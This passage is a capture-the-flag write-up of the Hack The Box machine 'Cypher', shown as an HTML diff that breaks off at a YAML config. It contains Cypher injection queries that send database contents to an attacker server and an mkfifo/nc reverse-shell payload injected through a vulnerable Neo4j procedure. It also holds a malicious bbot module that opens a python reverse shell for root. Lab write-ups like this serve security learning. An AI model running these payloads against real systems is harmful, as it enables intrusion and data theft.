+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br></pre></td><td class="code"><pre><span class="line">❯ rustscan <span class="attr">-a</span> cypher.htb <span class="attr">--</span> <span class="attr">-Pn</span> <span class="attr">-sC</span> <span class="attr">-sV</span></span><br><span class="line">.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.</span><br><span class="line">| &#123;&#125;  &#125;| &#123; &#125; |&#123; &#123;__ &#123;_   _&#125;&#123; &#123;__  /  ___&#125; / &#123;&#125; \ |  `| |</span><br><span class="line">| .-. \| &#123;_&#125; |.-._&#125; &#125; | |  .-._&#125; &#125;\     &#125;/  /\  \| |\  |</span><br><span class="line">`-<span class="string">&#x27; `-&#x27;</span>`-----<span class="string">&#x27;`----&#x27;</span>  `-<span class="string">&#x27;  `----&#x27;</span>  `---<span class="string">&#x27; `-&#x27;</span>  `-<span class="string">&#x27;`-&#x27;</span> `-<span class="string">&#x27;</span></span><br><span class="line"><span class="string">The Modern Day Port Scanner.</span></span><br><span class="line"><span class="string">________________________________________</span></span><br><span class="line"><span class="string">: https://discord.gg/GFrQsGy           :</span></span><br><span class="line"><span class="string">: https://github.com/RustScan/RustScan :</span></span><br><span class="line"><span class="string"> --------------------------------------</span></span><br><span class="line"><span class="string">Nmap? More like slowmap.🐢</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">[~] The config file is expected to be at &quot;/home/sensei/.rustscan.toml&quot;</span></span><br><span class="line"><span class="string">[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers</span></span><br><span class="line"><span class="string">[!] Your file limit is very small, which negatively impacts RustScan&#x27;</span>s speed. Use the Docker image, or up the Ulimit with <span class="string">&#x27;--ulimit 5000&#x27;</span>. </span><br><span class="line">Open 10.10.11.57:22</span><br><span class="line">Open 10.10.11.57:80</span><br><span class="line">[~] Starting Script(s)</span><br><span class="line">[&gt;] Script to be run Some(<span class="string">&quot;nmap -vvv -p &#123;&#123;port&#125;&#125; &#123;&#123;ip&#125;&#125;&quot;</span>)</span><br><span class="line"></span><br><span class="line">Host discovery disabled (-Pn). All addresses will be marked <span class="string">&#x27;up&#x27;</span> and scan <span class="built_in">times</span> may be slower.</span><br><span class="line">[~] Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-03-27 08:43 WAT</span><br><span class="line">NSE: Loaded 156 scripts <span class="keyword">for</span> scanning.</span><br><span class="line">NSE: Script Pre-scanning.</span><br><span class="line">NSE: Starting runlevel 1 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:43</span><br><span class="line">Completed NSE at 08:43, 0.00s elapsed</span><br><span class="line">NSE: Starting runlevel 2 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:43</span><br><span class="line">Completed NSE at 08:43, 0.00s elapsed</span><br><span class="line">NSE: Starting runlevel 3 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:43</span><br><span class="line">Completed NSE at 08:43, 0.00s elapsed</span><br><span class="line">Initiating Connect Scan at 08:43</span><br><span class="line">Scanning cypher.htb (10.10.11.57) [2 ports]</span><br><span class="line">Discovered open port 22/tcp on 10.10.11.57</span><br><span class="line">Discovered open port 80/tcp on 10.10.11.57</span><br><span class="line">Completed Connect Scan at 08:43, 0.20s elapsed (2 total ports)</span><br><span class="line">Initiating Service scan at 08:44</span><br><span class="line">Scanning 2 services on cypher.htb (10.10.11.57)</span><br><span class="line">Completed Service scan at 08:44, 14.69s elapsed (2 services on 1 host)</span><br><span class="line">NSE: Script scanning 10.10.11.57.</span><br><span class="line">NSE: Starting runlevel 1 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:44</span><br><span class="line">Completed NSE at 08:44, 7.12s elapsed</span><br><span class="line">NSE: Starting runlevel 2 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:44</span><br><span class="line">Completed NSE at 08:44, 1.07s elapsed</span><br><span class="line">NSE: Starting runlevel 3 (of 3) scan.</span><br><span class="line">Initiating NSE at 08:44</span><br><span class="line">Completed NSE at 08:44, 0.00s elapsed</span><br><span class="line">Nmap scan report <span class="keyword">for</span> cypher.htb (10.10.11.57)</span><br><span class="line">Host is up, received user-set (0.20s latency).</span><br><span class="line">Scanned at 2025-03-27 08:43:58 WAT <span class="keyword">for</span> 25s</span><br><span class="line"></span><br><span class="line">PORT   STATE SERVICE REASON  VERSION</span><br><span class="line">22/tcp open  ssh     syn-ack OpenSSH 9.6p1 Ubuntu 3ubuntu13.8 (Ubuntu Linux; protocol 2.0)</span><br><span class="line">| ssh-hostkey: </span><br><span class="line">|   256 be:68:db:82:8e:63:32:45:54:46:b7:08:7b:3b:52:b0 (ECDSA)</span><br><span class="line">| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBMurODrr5ER4wj9mB2tWhXcLIcrm4Bo1lIEufLYIEBVY4h4ZROFj2+WFnXlGNqLG6ZB+DWQHRgG/6wg71wcElxA=</span><br><span class="line">|   256 e5:5b:34:f5:54:43:93:f8:7e:b6:69:4c:ac:d6:3d:23 (ED25519)</span><br><span class="line">|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEqadcsjXAxI3uSmNBA8HUMR3L4lTaePj3o6vhgPuPTi</span><br><span class="line">80/tcp open  http    syn-ack nginx 1.24.0 (Ubuntu)</span><br><span class="line">|_http-title: GRAPH ASM</span><br><span class="line">| http-methods: </span><br><span class="line">|_  Supported Methods: GET HEAD</span><br><span class="line">|_http-server-header: nginx/1.24.0 (Ubuntu)</span><br><span class="line">Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Ffuf's output</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/ceee1d75-8398-4293-b3e3-925b6e6cdc41" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/ceee1d75-8398-4293-b3e3-925b6e6cdc41'><img src="https://github.com/user-attachments/assets/ceee1d75-8398-4293-b3e3-925b6e6cdc41" alt="image"></p>
 <ul>
 <li>I discovered this jar in which will later be explained.It is crucial in another stage.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/87250fcc-9f25-45fe-84bd-e3e5deb27aff" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/87250fcc-9f25-45fe-84bd-e3e5deb27aff'><img src="https://github.com/user-attachments/assets/87250fcc-9f25-45fe-84bd-e3e5deb27aff" alt="image"></p>
 <ul>
 <li>I tested the login page with single quote and got this giant blob of error.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/d0fb74a9-3e97-4bc1-8447-46e2a3fadc6d" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/d0fb74a9-3e97-4bc1-8447-46e2a3fadc6d'><img src="https://github.com/user-attachments/assets/d0fb74a9-3e97-4bc1-8447-46e2a3fadc6d" alt="image"></p>
 <ul>
 <li>Lets look at it closer with curl because notification box disappears after some seconds.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/bb3610b1-c224-4c9b-9544-c050803b49ba" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/bb3610b1-c224-4c9b-9544-c050803b49ba'><img src="https://github.com/user-attachments/assets/bb3610b1-c224-4c9b-9544-c050803b49ba" alt="image"></p>
 <ul>
 <li>I discovered it is a neo4j database which is a graph type of  database.A graph database is defined as a specialized, single-purpose platform for creating and manipulating graphs. Graphs contain nodes, edges, and properties, all of which are used to represent and store data in a way that relational databases are not equipped to do as explained <a target="_blank" rel="noopener" href="https://www.oracle.com/ng/autonomous-database/what-is-graph-database/">here</a>.I got an interesting <a target="_blank" rel="noopener" href="https://hackmd.io/@Chivato/rkAN7Q9NY#Fun-with-Cypher-Injections">article</a> to exploit it.The vulnerability is termed <code>cypher injection</code>.</li>
 </ul>
 <hr>
-<h3 id="data-exfiltration-from-neo4j-db-with-ssrf-rabbit-hole">Data exfiltration from neo4j db with SSRF [Rabbit hole]</h3>
+<h3 id="data-exfiltration-from-neo4j-db-with-ssrf-rabbit-hole"><a href="#data-exfiltration-from-neo4j-db-with-ssrf-rabbit-hole" class="headerlink" title="data-exfiltration-from-neo4j-db-with-ssrf-rabbit-hole"></a>Data exfiltration from neo4j db with SSRF [Rabbit hole]</h3>
 <hr>
 <ul>
 <li>A key method to exfiltrate nodes im a neo4j db is <code>SSRF</code>.Before exploiting and reading data, we have to read the nodes and this achieved through the <code>CALL data.labels()</code> function.First of all,set a python <code>http.server</code>,Query-:</li>
 </ul>
-<pre><code class="language-query">' OR 1=1 WITH 1337 AS x CALL db.labels() YIELD label AS d LOAD CSV FROM 'http://[http server]/[point to an actual file]?help='+d AS y RETURN y//
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#x27; OR 1=1 WITH 1337 AS x CALL db.labels() YIELD label AS d LOAD CSV FROM &#x27;http://[http server]/[point to an actual file]?help=&#x27;+d AS y RETURN y//</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Result-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/ccc8a69c-14f6-4d86-88d2-7df6555bed74" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/ccc8a69c-14f6-4d86-88d2-7df6555bed74'><img src="https://github.com/user-attachments/assets/ccc8a69c-14f6-4d86-88d2-7df6555bed74" alt="image"></p>
 <ul>
 <li>Read nodes with -:</li>
 </ul>
-<pre><code class="language-query">1' OR 1=1 WITH 1 as a MATCH (f:&lt;node&gt;) UNWIND keys(f) as p LOAD CSV FROM 'http://&lt;server&gt;/&lt;point to a real file&gt;?' + p +'='+toString(f[p]) as l RETURN 0 as _0 //
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1&#x27; OR 1=1 WITH 1 as a MATCH (f:&lt;node&gt;) UNWIND keys(f) as p LOAD CSV FROM &#x27;http://&lt;server&gt;/&lt;point to a real file&gt;?&#x27; + p +&#x27;=&#x27;+toString(f[p]) as l RETURN 0 as _0 //</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Result for node <code>USER</code>,<code>SHA1</code>-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/1be00b57-3d91-43b0-aeaf-c609d019ce64" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/1be00b57-3d91-43b0-aeaf-c609d019ce64'><img src="https://github.com/user-attachments/assets/1be00b57-3d91-43b0-aeaf-c609d019ce64" alt="image"></p>
 <ul>
 <li>Rabbit hole concluded</li>
 <li>Cypher allows installation of custom functions and the jar file provided by the challenge creators is a custom function tagged as APOC <a target="_blank" rel="noopener" href="https://www.varonis.com/blog/neo4jection-secrets-data-and-cloud-exploits">here</a>.I decompiled the jar file  with a site and this is the output.</li>
 </ul>
-<pre><code class="language-java">package com.cypher.neo4j.apoc;
-
-import java.io.BufferedReader;
-import java.io.InputStreamReader;
-import java.util.Arrays;
-import java.util.concurrent.TimeUnit;
-import java.util.stream.Stream;
-import org.neo4j.procedure.Description;
-import org.neo4j.procedure.Mode;
-import org.neo4j.procedure.Name;
-import org.neo4j.procedure.Procedure;
-
-public class CustomFunctions &#123;
-   @Procedure(
-      name = &quot;custom.getUrlStatusCode&quot;,
-      mode = Mode.READ
-   )
-   @Description(&quot;Returns the HTTP status code for the given URL as a string&quot;)
-   public Stream&lt;CustomFunctions.StringOutput&gt; getUrlStatusCode(@Name(&quot;url&quot;) String url) throws Exception &#123;
-      if (!url.toLowerCase().startsWith(&quot;http://&quot;) &amp;&amp; !url.toLowerCase().startsWith(&quot;https://&quot;)) &#123;
-         url = &quot;https://&quot; + url;
-      &#125;
-
-      String[] command = new String[]&#123;&quot;/bin/sh&quot;, &quot;-c&quot;, &quot;curl -s -o /dev/null --connect-timeout 1 -w %&#123;http_code&#125; &quot; + url&#125;;
-      System.out.println(&quot;Command: &quot; + Arrays.toString(command));
-      Process process = Runtime.getRuntime().exec(command);
-      BufferedReader inputReader = new BufferedReader(new InputStreamReader(process.getInputStream()));
-      BufferedReader errorReader = new BufferedReader(new InputStreamReader(process.getErrorStream()));
-      StringBuilder errorOutput = new StringBuilder();
-
-      String line;
-      while((line = errorReader.readLine()) != null) &#123;
-         errorOutput.append(line).append(&quot;\n&quot;);
-      &#125;
-
-      String statusCode = inputReader.readLine();
-      System.out.println(&quot;Status code: &quot; + statusCode);
-      boolean exited = process.waitFor(10L, TimeUnit.SECONDS);
-      if (!exited) &#123;
-         process.destroyForcibly();
-         statusCode = &quot;0&quot;;
-         System.err.println(&quot;Process timed out after 10 seconds&quot;);
-      &#125; else &#123;
-         int exitCode = process.exitValue();
-         if (exitCode != 0) &#123;
-            statusCode = &quot;0&quot;;
-            System.err.println(&quot;Process exited with code &quot; + exitCode);
-         &#125;
-      &#125;
-
-      if (errorOutput.length() &gt; 0) &#123;
-         System.err.println(&quot;Error output:\n&quot; + errorOutput.toString());
-      &#125;
-
-      return Stream.of(new CustomFunctions.StringOutput(statusCode));
-   &#125;
-
-   public static class StringOutput &#123;
-      public String statusCode;
-
-      public StringOutput(String statusCode) &#123;
-         this.statusCode = statusCode;
-      &#125;
-   &#125;
-&#125;
-</code></pre>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">package</span> com.cypher.neo4j.apoc;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.BufferedReader;</span><br><span class="line"><span class="keyword">import</span> java.io.InputStreamReader;</span><br><span class="line"><span class="keyword">import</span> java.util.Arrays;</span><br><span class="line"><span class="keyword">import</span> java.util.concurrent.TimeUnit;</span><br><span class="line"><span class="keyword">import</span> java.util.stream.Stream;</span><br><span class="line"><span class="keyword">import</span> org.neo4j.procedure.Description;</span><br><span class="line"><span class="keyword">import</span> org.neo4j.procedure.Mode;</span><br><span class="line"><span class="keyword">import</span> org.neo4j.procedure.Name;</span><br><span class="line"><span class="keyword">import</span> org.neo4j.procedure.Procedure;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">CustomFunctions</span> &#123;</span><br><span class="line">   <span class="meta">@Procedure(</span></span><br><span class="line"><span class="meta">      name = &quot;custom.getUrlStatusCode&quot;,</span></span><br><span class="line"><span class="meta">      mode = Mode.READ</span></span><br><span class="line"><span class="meta">   )</span></span><br><span class="line">   <span class="meta">@Description(&quot;Returns the HTTP status code for the given URL as a string&quot;)</span></span><br><span class="line">   <span class="keyword">public</span> <span class="type">Stream</span>&lt;CustomFunctions.StringOutput&gt; <span class="title function_">getUrlStatusCode</span><span class="params">(<span class="meta">@Name(&quot;url&quot;)</span> String url)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">      <span class="keyword">if</span> (!url.toLowerCase().startsWith(<span class="string">&quot;http://&quot;</span>) &amp;&amp; !url.toLowerCase().startsWith(<span class="string">&quot;https://&quot;</span>)) &#123;</span><br><span class="line">         url = <span class="string">&quot;https://&quot;</span> + url;</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">      <span class="type">String</span>[] <span class="variable">command</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;/bin/sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, <span class="string">&quot;curl -s -o /dev/null --connect-timeout 1 -w %&#123;http_code&#125; &quot;</span> + url&#125;;</span><br><span class="line">      System.out.println(<span class="string">&quot;Command: &quot;</span> + Arrays.toString(command));</span><br><span class="line">      <span class="type">Process</span> <span class="variable">process</span> <span class="operator">=</span> Runtime.getRuntime().exec(command);</span><br><span class="line">      <span class="type">BufferedReader</span> <span class="variable">inputReader</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BufferedReader</span>(<span class="keyword">new</span> <span class="title class_">InputStreamReader</span>(process.getInputStream()));</span><br><span class="line">      <span class="type">BufferedReader</span> <span class="variable">errorReader</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BufferedReader</span>(<span class="keyword">new</span> <span class="title class_">InputStreamReader</span>(process.getErrorStream()));</span><br><span class="line">      <span class="type">StringBuilder</span> <span class="variable">errorOutput</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">StringBuilder</span>();</span><br><span class="line"></span><br><span class="line">      String line;</span><br><span class="line">      <span class="keyword">while</span>((line = errorReader.readLine()) != <span class="literal">null</span>) &#123;</span><br><span class="line">         errorOutput.append(line).append(<span class="string">&quot;\n&quot;</span>);</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">      <span class="type">String</span> <span class="variable">statusCode</span> <span class="operator">=</span> inputReader.readLine();</span><br><span class="line">      System.out.println(<span class="string">&quot;Status code: &quot;</span> + statusCode);</span><br><span class="line">      <span class="type">boolean</span> <span class="variable">exited</span> <span class="operator">=</span> process.waitFor(<span class="number">10L</span>, TimeUnit.SECONDS);</span><br><span class="line">      <span class="keyword">if</span> (!exited) &#123;</span><br><span class="line">         process.destroyForcibly();</span><br><span class="line">         statusCode = <span class="string">&quot;0&quot;</span>;</span><br><span class="line">         System.err.println(<span class="string">&quot;Process timed out after 10 seconds&quot;</span>);</span><br><span class="line">      &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">         <span class="type">int</span> <span class="variable">exitCode</span> <span class="operator">=</span> process.exitValue();</span><br><span class="line">         <span class="keyword">if</span> (exitCode != <span class="number">0</span>) &#123;</span><br><span class="line">            statusCode = <span class="string">&quot;0&quot;</span>;</span><br><span class="line">            System.err.println(<span class="string">&quot;Process exited with code &quot;</span> + exitCode);</span><br><span class="line">         &#125;</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">      <span class="keyword">if</span> (errorOutput.length() &gt; <span class="number">0</span>) &#123;</span><br><span class="line">         System.err.println(<span class="string">&quot;Error output:\n&quot;</span> + errorOutput.toString());</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">      <span class="keyword">return</span> Stream.of(<span class="keyword">new</span> <span class="title class_">CustomFunctions</span>.StringOutput(statusCode));</span><br><span class="line">   &#125;</span><br><span class="line"></span><br><span class="line">   <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">class</span> <span class="title class_">StringOutput</span> &#123;</span><br><span class="line">      <span class="keyword">public</span> String statusCode;</span><br><span class="line"></span><br><span class="line">      <span class="type">public</span> <span class="title function_">StringOutput</span><span class="params">(String statusCode)</span> &#123;</span><br><span class="line">         <span class="built_in">this</span>.statusCode = statusCode;</span><br><span class="line">      &#125;</span><br><span class="line">   &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The snippet below is vulnerable to command injection because the url argument used by the custom function <code>custom.getUrlStatusCode</code> is passed to a shell statement.We can end the statement with <code>;</code> and trigger our arbitrary statement.The statement is a curl statement being executed by the <code>sh</code> binary.</li>
 </ul>
-<pre><code class="language-java"> String[] command = new String[]&#123;&quot;/bin/sh&quot;, &quot;-c&quot;, &quot;curl -s -o /dev/null --connect-timeout 1 -w %&#123;http_code&#125; &quot; + url&#125;;
-      System.out.println(&quot;Command: &quot; + Arrays.toString(command));
-      Process process = Runtime.getRuntime().exec(command);
-      BufferedReader inputReader = new BufferedReader(new InputStreamReader(process.getInputStream()));
-      BufferedReader errorReader = new BufferedReader(new InputStreamReader(process.getErrorStream()));
-      StringBuilder errorOutput = new StringBuilder();
-
-      String line;
-</code></pre>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">String</span>[] <span class="variable">command</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;/bin/sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, <span class="string">&quot;curl -s -o /dev/null --connect-timeout 1 -w %&#123;http_code&#125; &quot;</span> + url&#125;;</span><br><span class="line">     System.out.println(<span class="string">&quot;Command: &quot;</span> + Arrays.toString(command));</span><br><span class="line">     <span class="type">Process</span> <span class="variable">process</span> <span class="operator">=</span> Runtime.getRuntime().exec(command);</span><br><span class="line">     <span class="type">BufferedReader</span> <span class="variable">inputReader</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BufferedReader</span>(<span class="keyword">new</span> <span class="title class_">InputStreamReader</span>(process.getInputStream()));</span><br><span class="line">     <span class="type">BufferedReader</span> <span class="variable">errorReader</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BufferedReader</span>(<span class="keyword">new</span> <span class="title class_">InputStreamReader</span>(process.getErrorStream()));</span><br><span class="line">     <span class="type">StringBuilder</span> <span class="variable">errorOutput</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">StringBuilder</span>();</span><br><span class="line"></span><br><span class="line">     String line;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>POC to pop a rev shell-:</li>
 </ul>
-<pre><code class="language-neo4j">1' OR 1=1 WITH 1337 AS x CALL custom.getUrlStatusCode('http://10.10.14.84:8002/zz?id=`rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2&gt;&amp;1|nc 10.10.14.84 8001 &gt;/tmp/f`') YIELD statusCode LOAD CSV FROM 'http://10.10.14.84:8002/zz?statuscode='+statusCode AS y RETURN y//
-</code></pre>
-<p><img src="https://github.com/user-attachments/assets/2e51741c-e513-43cb-9be9-e38d25b9b6fa" alt="image"></p>
-<p><img src="https://github.com/user-attachments/assets/8c81c787-16db-4a85-b982-59dd93e208b5" alt="image"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1&#x27; OR 1=1 WITH 1337 AS x CALL custom.getUrlStatusCode(&#x27;http://10.10.14.84:8002/zz?id=`rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2&gt;&amp;1|nc 10.10.14.84 8001 &gt;/tmp/f`&#x27;) YIELD statusCode LOAD CSV FROM &#x27;http://10.10.14.84:8002/zz?statuscode=&#x27;+statusCode AS y RETURN y//</span><br></pre></td></tr></table></figure>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/2e51741c-e513-43cb-9be9-e38d25b9b6fa'><img src="https://github.com/user-attachments/assets/2e51741c-e513-43cb-9be9-e38d25b9b6fa" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/8c81c787-16db-4a85-b982-59dd93e208b5'><img src="https://github.com/user-attachments/assets/8c81c787-16db-4a85-b982-59dd93e208b5" alt="image"></p>
 <ul>
 <li>I ran linpeas.sh and discovered this password which works fors for user <code>graphasm</code>.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/004270a0-10a8-4c15-bb8d-b4a6bdfa5c88" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/004270a0-10a8-4c15-bb8d-b4a6bdfa5c88'><img src="https://github.com/user-attachments/assets/004270a0-10a8-4c15-bb8d-b4a6bdfa5c88" alt="image"></p>
 <ul>
 <li>User <code>graphasm</code>-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/f4c10ba2-47ec-4ccd-8210-a76b16922c10" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/f4c10ba2-47ec-4ccd-8210-a76b16922c10'><img src="https://github.com/user-attachments/assets/f4c10ba2-47ec-4ccd-8210-a76b16922c10" alt="image"></p>
 <hr>
-<h3 id="arbitrary-code-execution-in-bbot">Arbitrary Code Execution in  bbot</h3>
+<h3 id="arbitrary-code-execution-in-bbot"><a href="#arbitrary-code-execution-in-bbot" class="headerlink" title="arbitrary-code-execution-in-bbot"></a>Arbitrary Code Execution in  bbot</h3>
 <hr>
 <ul>
 <li>I checked if user <code>graphasm</code> can run a binary with as root with <code>sudo -l</code>.I discovered the graphasm can do that with <code>bbot</code> binary.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/92e40bcf-c2f9-4785-bc9b-f4fa06b92bf9" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/92e40bcf-c2f9-4785-bc9b-f4fa06b92bf9'><img src="https://github.com/user-attachments/assets/92e40bcf-c2f9-4785-bc9b-f4fa06b92bf9" alt="image"></p>
 <ul>
 <li>Bbot is a bug bounty tool for enumeration.I dived into the documentation to check for features that we can use for privilege escalation e.g file write.file read and scripts code execution.Then, I discovered this feature that allows us load custom modules writtnen with python.
 This <a target="_blank" rel="noopener" href="https://www.blacklanternsecurity.com/bbot/Stable/dev/module_howto/">article</a> in the documentation explains how to go about it.We can abuse this feature to execute code.The malicious module is named <code>dirty</code> and the code snippet is the poc.It imports <code>os</code> and uses the <code>system()</code> function to trigger a python reverse shell.</li>
 </ul>
-<pre><code class="language-python">import os
-from bbot.modules.base import BaseModule
-
-payload = &quot;python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\&quot;10.10.14.84\&quot;,8001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\&quot;bash\&quot;)'&quot;
-class dirty(BaseModule):
-     print(&quot;I ran your dirty exploit,sensei!!!!&quot;)
-     os.system(payload)
-</code></pre>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> os</span><br><span class="line"><span class="keyword">from</span> bbot.modules.base <span class="keyword">import</span> BaseModule</span><br><span class="line"></span><br><span class="line">payload = <span class="string">&quot;python3 -c &#x27;import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\&quot;10.10.14.84\&quot;,8001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\&quot;bash\&quot;)&#x27;&quot;</span></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">dirty</span>(<span class="title class_ inherited__">BaseModule</span>):</span><br><span class="line">     <span class="built_in">print</span>(<span class="string">&quot;I ran your dirty exploit,sensei!!!!&quot;</span>)</span><br><span class="line">     os.<span class="title function_ invoke__">system</span>(payload)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Before a module can be loaded,you need to specify the custom directory to it is located because all modules should be in <code>bbot/modules</code> and we don't have write access to it.The snippet should be added to the <code>yaml</code> file.In my own case,it will be <code>/home/graphasm</code>.</li>
 </ul>
-<pre><code class="language-yaml">module_dirs:
